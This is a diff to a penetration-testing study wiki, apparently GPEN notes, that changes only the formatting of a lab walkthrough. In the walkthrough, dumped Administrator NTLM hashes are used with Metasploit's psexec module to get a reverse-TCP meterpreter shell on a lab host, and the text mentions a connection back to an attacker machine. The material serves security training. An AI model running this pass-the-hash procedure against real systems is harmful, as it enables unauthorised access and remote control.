@@ -51,12 +51,10 @@ Once injected, it would connect to the attacker machine (192.168.1.30:1337) list
 For this scenario, the Administrator NTLM password hashes acquired through hashdump were used to log in to win10-client1 (192.168.1.11) remotely. 
 ![](https://github.com/btforensics/GPENBuddyT/blob/main/wiki_images/hashdump.png)
 
-In metasploit type the following
-
+In metasploit type the following:
 `use exploit/windows/psexec`
 
-Input the following parameters
-
+Input the following parameters:
 ```
 set rhosts 192.168.1.2
 set SMBUser Administrator
@@ -64,7 +62,6 @@ set SMBPass
 set payload windows/x64/meterpreter/reverse_tcp
 set lport 1234
 ```
-
 ![](https://github.com/btforensics/GPENBuddyT/blob/main/wiki_images/psexec.png)
 
 Type run, meterpreter shell will be established
